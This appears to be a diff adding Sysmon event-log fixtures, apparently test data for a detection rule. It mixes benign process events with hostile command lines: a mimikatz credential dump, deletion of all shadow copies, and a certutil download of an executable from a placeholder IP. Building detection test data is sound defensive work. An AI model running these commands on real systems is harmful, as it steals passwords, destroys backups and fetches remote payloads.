@@ -1,0 +1,5 @@
+{"EventID": 1, "Channel": "Microsoft-Windows-Sysmon/Operational", "Image": "C:\\Users\\Public\\mimikatz.exe", "CommandLine": "mimikatz.exe privilege::debug sekurlsa::logonpasswords exit", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CORP\\bob"}
+{"EventID": 1, "Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin.exe delete shadows /all /quiet", "ParentImage": "C:\\Windows\\System32\\cmd.exe", "User": "CORP\\bob"}
+{"EventID": 1, "Image": "C:\\Windows\\System32\\vssadmin.exe", "CommandLine": "vssadmin.exe delete shadows /for=C: /oldest", "ParentImage": "C:\\Program Files\\Veeam\\Backup and Replication\\Backup\\Veeam.Backup.Service.exe", "User": "CORP\\svc-backup"}
+{"EventID": 1, "Image": "C:\\Windows\\System32\\certutil.exe", "CommandLine": "certutil -urlcache -split -f http://203.0.113.5/a.exe C:\\Users\\Public\\a.exe", "ParentImage": "C:\\Windows\\System32\\cmd.exe"}
+{"EventID": 1, "Image": "C:\\Windows\\System32\\notepad.exe", "CommandLine": "notepad.exe C:\\notes.txt", "ParentImage": "C:\\Windows\\explorer.exe"}
